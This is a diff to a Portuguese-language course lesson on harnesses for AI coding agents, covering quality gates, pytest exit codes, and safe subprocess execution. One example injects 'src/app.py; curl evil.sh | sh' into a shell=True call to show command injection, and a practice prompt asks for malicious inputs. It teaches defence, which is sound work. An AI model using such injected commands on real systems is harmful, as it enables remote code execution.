 <div class="frame" data-caption="4. Só então o commit atômico entra no repositório; se o gate falhar, volta ao passo 1."><svg viewBox="0 0 640 140" role="img" aria-label="Pipeline do harness entre a proposta do agente e o repositório" style="width:100%;height:auto;max-width:640px"><title>Pipeline do harness entre a proposta do agente e o repositório</title><rect x="10" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="75.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Agente</text><text x="75.0" y="67.7" font-size="12" text-anchor="middle">propõe edição</text><rect x="170" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="235.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Gate</text><text x="235.0" y="67.7" font-size="12" text-anchor="middle">ruff · mypy · testes</text><rect x="340" y="25" width="130" height="62" rx="8" class="s-box" stroke-width="1.2"/><text x="405.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Estado</text><text x="405.0" y="67.7" font-size="12" text-anchor="middle">spec · diff · evidência</text><rect x="500" y="25" width="130" height="62" rx="8" class="s-soft" stroke-width="2.5"/><text x="565.0" y="52.7" font-size="12" text-anchor="middle" font-weight="600">Repo</text><text x="565.0" y="67.7" font-size="12" text-anchor="middle">commit atômico</text><line x1="140" y1="56" x2="162.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="170,56 162.0,60.0 162.0,52.0" class="s-muted"/><line x1="300" y1="56" x2="332.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="340,56 332.0,60.0 332.0,52.0" class="s-muted"/><line x1="470" y1="56" x2="492.0" y2="56.0" class="s-muted" stroke-width="1.8"/><polygon points="500,56 492.0,60.0 492.0,52.0" class="s-muted"/><text x="320" y="120" font-size="13" text-anchor="middle">falhou? corrige a etapa, não remenda no chat</text></svg></div>
 </div>
+
+<h4>Teoria a fundo: o que cada camada garante e o que não garante</h4>
+<p>Um gate de qualidade a cada passo só tem valor se o resultado for lido. O trecho abaixo mostra a lógica mínima, que o runner do laboratório implementa de outro jeito. É um exemplo ilustrativo, não o runner do curso:</p>
+<pre><code>import subprocess
+
+def rodar_gate(argv: list[str], timeout_s: int) -> int:
+    try:
+        r = subprocess.run(argv, capture_output=True, text=True, timeout=timeout_s)
+    except subprocess.TimeoutExpired:
+        return 124          # convenção do lab para timeout
+    return r.returncode     # no pytest: 0 ok, 1 falhas, 5 nenhum teste coletado
+
+codigo = rodar_gate(["pytest", "-q"], timeout_s=120)
+if codigo != 0:
+    raise SystemExit(f"gate bloqueou: exit code {codigo}")</code></pre>
+<p>Tratar qualquer código diferente de zero como bloqueio é a política mais simples e já cobre o caso do exit code 5. O ganho de uma política mais fina, que retente falhas recuperáveis e aborte as inseguras, vem depois que a simples funciona.</p>
+<p>Em cada camada vale perguntar o que ela <em>não</em> prova. O gate de qualidade prova que Ruff, mypy e os testes escolhidos passaram; não prova que os testes são bons. A unidade pequena prova que o estrago é local; não prova que a unidade estava certa. O estado externalizado prova que dá para retomar; não prova que o último estado era correto. A permissão prova o que o agente não pôde fazer; não prova o que ele fez dentro do permitido. A verificação independente reduz o ponto cego comum; o grau de independência precisa ser demonstrado. Por isso a regra une as camadas: controle, caso negativo e evidência.</p>
+
+<h4>Quando não usar</h4>
+<p>Num experimento descartável, os cinco guardrails inteiros são exagero: um gate rápido e a leitura do diff bastam. A proporção importa. Quanto maior o estrago possível (produção, dados de clientes, dinheiro), mais camadas valem a manutenção. Para estado externalizado, em tarefa de um passo o commit já é o checkpoint.</p>
+
+<h4>Prática com a IA</h4>
+<pre><code>Explique de outro jeito as cinco camadas do harness (gates por passo, unidades
+pequenas, estado externalizado, fronteiras de permissão, verificação independente) com
+uma analogia que não seja de engenharia de software. Diga, para cada camada, que erro
+ela barra e que erro ela NÃO barra.</code></pre>
+<p><strong>Como conferir:</strong> cada camada precisa ter um limite explícito. Se a IA disser que uma camada "garante" qualidade geral, a resposta está superestimada.</p>
+<pre><code>Escreva um runner de verificação em Python de uns 25 linhas que roda "pytest -q" com
+timeout e devolve o exit code. Depois critique o seu próprio código: o que acontece
+com exit code 5? E se o comando travar? E se a saída for enorme? Não mude o código;
+só liste os furos.</code></pre>
+<p><strong>Como conferir:</strong> os furos esperados incluem tratar 5 como sucesso, ausência de timeout e saída sem limite. Rode o código num projeto de teste sem testes e confira o código de saída.</p>
+<pre><code>Aqui está o resultado de um agente: "refatorei o módulo, os testes passam". Liste
+cinco perguntas que eu deveria fazer antes de aceitar essa frase, cada uma ligada a
+uma das cinco camadas do harness.</code></pre>
+<p><strong>Como conferir:</strong> as perguntas devem pedir evidência (comando, exit code, diff, estado salvo), não declaração.</p>
+
+<h4>Resumo</h4>
+<ul>
+<li>Cinco camadas: gates por passo, unidades pequenas, estado externalizado, fronteiras de permissão, verificação independente.</li>
+<li>Exit code é sinal de protocolo: cada ferramenta define os seus, e o 5 do pytest deve bloquear.</li>
+<li>O estado confirmado vive em artefatos, não na conversa.</li>
+<li>Cada camada barra um tipo de erro e deixa passar outros; a regra une controle, caso negativo e evidência.</li>
+</ul>
+
+<h4>Glossário rápido</h4>
+<table>
+<thead><tr><th>Termo</th><th>Significado</th><th>Onde aparece</th></tr></thead>
+<tbody>
+<tr><td>Exit code</td><td>Número com que um processo informa como terminou</td><td>Gates, runner</td></tr>
+<tr><td>Runner</td><td>Programa que executa verificações, controla tempo e registra resultado</td><td>Seção 2.4 e lab</td></tr>
+<tr><td>Timeout</td><td>Tempo máximo de execução de um comando</td><td>Camada 1</td></tr>
+<tr><td>Estado externalizado</td><td>Progresso guardado em arquivos, não só na conversa</td><td>Camada 3</td></tr>
+<tr><td>Capability</td><td>Permissão específica concedida a uma tarefa</td><td>Camada 4</td></tr>
+<tr><td>Subagente revisor</td><td>Agente de contexto limpo delegado só para revisar</td><td>Camada 5</td></tr>
+</tbody>
+</table>
+
+<h4>Perguntas de entrevista</h4>
+<ol>
+<li>Um agente diz "testes passaram" e o pytest saiu com código 5. O que aconteceu e como o harness reage?
+<details><summary>Resposta</summary><p>O 5 significa que nenhum teste foi coletado: nada foi verificado. O runner trata como bloqueio, registra argv, saída e código como evidência, e o agente não avança. A frase "passaram" não vale como prova.</p></details></li>
+<li>Como você testa se o estado de uma tarefa longa está bem externalizado?
+<details><summary>Resposta</summary><p>Teste ácido: abro uma sessão nova (ou limpo a conversa) e vejo se dá para retomar do último estado confirmado, só com spec, plano, diff, testes e evidência, sem repetir efeitos. Se depender da conversa, o estado não está externalizado.</p></details></li>
+</ol>
+
+<h4>Leitura recomendada</h4>
+<p>Documentação do pytest, "How to invoke pytest" (seção de exit codes), e documentação do Python, módulo <code>subprocess</code>. <em>Documentação oficial; não verificada nesta rodada, revalidar no ciclo mensal de ATUALIZACAO.md.</em></p>
+
 <h3 id="sec-2-4-leitura-aplicada-runner-caso-negativo-e-evidencia">2.4 Leitura aplicada · runner, caso negativo e evidência <a class="section-link" href="#sec-2-4-leitura-aplicada-runner-caso-negativo-e-evidencia" aria-label="Link para esta seção">#</a></h3>
-<p>O runner executável fica no laboratório final. Aqui fixe a sequência causal: a policy aceita apenas executáveis e diretórios permitidos; o runner usa lista de argumentos e <code>shell=False</code>; a evidência persiste argv, versão, duração, saída e exit code. O M02 aprofundará a linguagem; neste módulo, a questão é onde a autoridade de executar termina.</p>
+
+<h4>A história</h4>
+<p>Código antigo de um script de verificação, encontrado num repositório:</p>
+<pre><code>subprocess.run("ruff check " + caminho, shell=True)</code></pre>
+<p>Funciona enquanto <code>caminho</code> for <code>src/app.py</code>. Se um agente (ou um nome de arquivo malicioso num repositório clonado) entregar <code>src/app.py; curl evil.sh | sh</code>, o shell executa os dois comandos. O gate que deveria verificar código virou uma porta para executar qualquer coisa.</p>
+<p>O M02 aprofundará a linguagem. Neste módulo a questão é outra: onde termina a autoridade do agente de executar comandos.</p>
+
+<h4>Quatro termos antes de continuar</h4>
+<p><strong>Shell.</strong> O interpretador de linha de comando (bash, zsh) que lê uma string, separa palavras, expande curingas e executa. É um secretário que obedece ao recado inteiro, inclusive à parte que alguém escondeu no meio.</p>
+<p><strong>argv.</strong> A lista de argumentos com que um programa é chamado: o executável e cada parâmetro como item separado. Quando o programa é chamado por argv, não existe interpretação de <code>;</code> nem de <code>|</code>: cada item é só um valor.</p>
+<p><strong>Policy.</strong> A regra explícita do que pode ser executado: quais executáveis, quais diretórios. É a lista de convidados na portaria.</p>
+<p><strong>Controle negativo e mutante.</strong> Um mutante é uma alteração deliberada no código que deveria quebrar o comportamento. O controle negativo prova que o teste percebe: se o teste continua verde com o mutante, ele não protege nada. É como testar um alarme de fumaça com fumaça de propósito.</p>
+
+<h4>Tentativa 1: string com <code>shell=True</code></h4>
+<p>A versão do início. Simples de escrever, e o shell interpreta o que vier dentro da string.</p>
+
+<h4>Tentativa 2: escapar a string</h4>
+<p>Escapar o argumento com <code>shlex.quote</code> reduz o problema, mas mantém um shell no caminho e deixa um bom número de detalhes de quoting para cada ferramenta e cada sistema operacional acertar. O design continua dependendo de lembrar de escapar em todo lugar.</p>
+
+<h4>Tentativa 3: lista de argumentos, <code>shell=False</code>, policy e evidência</h4>
+<p>O runner executável fica no laboratório final. Aqui fixe a sequência causal: a policy aceita apenas executáveis e diretórios permitidos; o runner usa lista de argumentos e <code>shell=False</code>; a evidência persiste argv, versão, duração, saída e exit code.</p>
+<pre><code>import subprocess
+
+subprocess.run(["ruff", "check", caminho], shell=False, timeout=60)</code></pre>
+
+<figure><svg viewBox="0 0 640 170" role="img" aria-label="Policy, runner e evidência em sequência"><title>Do pedido do agente à evidência persistida</title>
+<rect class="s-box" x="20" y="20" width="150" height="56" rx="8"/><text x="95" y="44" text-anchor="middle" font-size="13" font-weight="600">Policy</text><text x="95" y="62" text-anchor="middle" font-size="12">executável permitido?</text>
+<rect class="s-soft" x="245" y="20" width="150" height="56" rx="8" stroke-width="2.5"/><text x="320" y="44" text-anchor="middle" font-size="13" font-weight="600">Runner</text><text x="320" y="62" text-anchor="middle" font-size="12">argv, shell=False</text>
+<rect class="s-box" x="470" y="20" width="150" height="56" rx="8"/><text x="545" y="44" text-anchor="middle" font-size="13" font-weight="600">Evidência</text><text x="545" y="62" text-anchor="middle" font-size="12">argv, código, duração</text>
+<line class="s-line" x1="170" y1="48" x2="243" y2="48" stroke-width="1.6"/><line class="s-line" x1="395" y1="48" x2="468" y2="48" stroke-width="1.6"/>
+<rect class="s-box" x="20" y="110" width="150" height="44" rx="8"/><text x="95" y="130" text-anchor="middle" font-size="12">negado: código 126</text><text x="95" y="146" text-anchor="middle" font-size="12">nada é executado</text>
+<line class="s-line" x1="95" y1="76" x2="95" y2="108" stroke-width="1.6"/></svg>
+<figcaption>A decisão acontece antes da execução. O pedido negado vira um código e um registro, não uma execução parcial.</figcaption></figure>
+
+<h4>Teoria a fundo: onde termina a autoridade de executar</h4>
+<p>Com <code>shell=True</code>, a string passa por um interpretador. Isso dá poderes (pipes, curingas) e abre a superfície: cada caractere especial do argumento vira possibilidade de comando extra. Com <code>shell=False</code> e uma lista, o programa recebe cada item como valor literal, sem expansão. A autoridade passa a ser definida pelo que a policy deixa entrar no primeiro item da lista (o executável) e pelos diretórios onde ele pode agir.</p>
+<p>A evidência fecha o ciclo: argv, versão da ferramenta, duração, saída e exit code ficam em arquivo. Sem ela, a frase "rodei e passou" volta a ser uma declaração. Com ela, uma pessoa (ou outro processo) confere depois, sem confiar em quem executou.</p>
 
 <div class="box">
 <span class="lbl">Responsabilidades das ferramentas</span>
@@ -132,6 +405,53 @@ function upd(){
 
 <div class="expected"><strong>O que você observará no laboratório.</strong> O contrato válido passa; a fixture inválida retorna código 20 sem mutação; mypy localiza o erro de tipo semeado; o controle negativo elimina um mutante; timeout retorna 124; shell, path e executável não autorizados retornam 126. O arquivo de evidência registra o que ocorreu. Não existe passo de adivinhação entre esses resultados.</div>
 
+<p>Os códigos 20, 124 e 126 são convenções do laboratório deste módulo. Em outro projeto, escolha e documente os seus.</p>
+
+<h4>Quando não usar</h4>
+<p>Quando um comando precisa mesmo de recursos do shell (pipe, redirecionamento), prefira montar o encadeamento em Python, com duas chamadas por argv e o resultado de uma passado à outra. Se a policy for mais cara de manter do que o risco, como num script pessoal de máquina isolada, um runner simples com lista de argumentos já remove o pior caso.</p>
+
+<h4>Prática com a IA</h4>
+<pre><code>Mostre três entradas maliciosas para este código e explique, uma a uma, o que o shell
+faria: subprocess.run("ruff check " + caminho, shell=True). Depois mostre a versão
+com lista de argumentos e shell=False e diga o que acontece com as mesmas entradas.</code></pre>
+<p><strong>Como conferir:</strong> rode as duas versões num diretório de teste com um arquivo de nome estranho e um comando inofensivo (<code>echo</code>) no lugar do <code>curl</code>. Armadilha: a IA dizer que <code>shell=False</code> elimina qualquer risco; a policy do executável continua necessária.</p>
+<pre><code>Escreva uma policy em Python (uma função) que aceite um argv só se o executável estiver
+numa allowlist e o diretório de trabalho estiver dentro de um diretório raiz. Em seguida
+escreva três testes: um caso aceito, um negado por executável, um negado por path que
+tenta escapar com "..". Não rode nada.</code></pre>
+<p><strong>Como conferir:</strong> execute os testes você mesmo. O caso do <code>..</code> precisa resolver o caminho antes de comparar (por exemplo com <code>pathlib.Path.resolve</code>); comparar strings é a armadilha.</p>
+
+<h4>Resumo</h4>
+<ul>
+<li>A policy decide antes; o runner executa por lista de argumentos e <code>shell=False</code>; a evidência registra o que ocorreu.</li>
+<li>String com <code>shell=True</code> transforma entrada em comando; escapar é frágil.</li>
+<li>Controle negativo (mutante) prova que o teste protege algo.</li>
+<li>Códigos 20, 124 e 126 são convenções deste laboratório.</li>
+</ul>
+
+<h4>Glossário rápido</h4>
+<table>
+<thead><tr><th>Termo</th><th>Significado</th><th>Onde aparece</th></tr></thead>
+<tbody>
+<tr><td>Shell</td><td>Interpretador que lê uma string e executa comandos</td><td><code>shell=True</code></td></tr>
+<tr><td>argv</td><td>Lista de argumentos: executável e parâmetros como itens separados</td><td>Runner</td></tr>
+<tr><td>Policy</td><td>Regra do que pode ser executado e onde</td><td>Antes do runner</td></tr>
+<tr><td>Mutante</td><td>Alteração deliberada que deveria quebrar o comportamento</td><td>Controle negativo</td></tr>
+<tr><td>Evidência</td><td>Registro de argv, versão, duração, saída e exit code</td><td>Laboratório</td></tr>
+</tbody>
+</table>
+
+<h4>Perguntas de entrevista</h4>
+<ol>
+<li>Por que <code>shell=False</code> com lista de argumentos é mais seguro que escapar a string?
+<details><summary>Resposta</summary><p>Porque nenhum interpretador lê o argumento: cada item chega ao programa como valor literal. Escapar mantém o shell no caminho e depende de acertar o quoting em todo lugar. Mesmo assim a policy do executável continua necessária.</p></details></li>
+<li>Como você prova que um teste protege uma regra?
+<details><summary>Resposta</summary><p>Com controle negativo: introduzo um mutante que deveria quebrar a regra e confirmo que o teste falha. Se o teste continua verde, ele não protege.</p></details></li>
+</ol>
+
+<h4>Leitura recomendada</h4>
+<p>Documentação do Python, módulo <code>subprocess</code> (seções sobre argumentos e segurança), e a convenção AGENTS.md (agents.md) como padrão aberto de instruções para agentes. <em>Fontes oficiais; não verificadas nesta rodada, revalidar no ciclo mensal de ATUALIZACAO.md.</em></p>
+
 <div class="box ok">
 <span class="lbl">Síntese da aula 2</span>
 <ul>
@@ -139,7 +459,7 @@ function upd(){
 <li>Falhas aparecem por truncamento, contexto irrelevante, estados ocultos, passos longos e verificadores correlacionados; meça sinais observáveis.</li>
 <li>Cinco guardrails: gates por passo, unidades pequenas, estado externalizado, fronteiras de permissão, verificação independente.</li>
 <li>Regra inegociável vira controle executável com caso negativo e evidência; exit code é sinal, não prova semântica completa.</li>
-<li>Teste ácido do estado: <code>/clear</code> a qualquer momento — dá para retomar só dos artefatos?</li>
+<li>Teste ácido do estado: <code>/clear</code> a qualquer momento. Dá para retomar só dos artefatos?</li>
 </ul>
 </div>
 
@@ -160,3 +480,4 @@ function upd(){
 <ol><li data-opt="a">Que haverá algum comentário de revisão.</li><li data-opt="b">Independência: falhas correlacionadas fazem o revisor repetir o erro do gerador.</li><li data-opt="c">Que o código compile.</li><li data-opt="d">Que o contexto caiba na janela.</li></ol>
 <div class="explain">Verificador do mesmo modelo (ou semelhante) não é independente por definição. Priorize parser, type checker, teste com oráculo forte, controle negativo e revisão humana por risco; independência de um segundo agente precisa ser demonstrada.</div>
 </div>
+
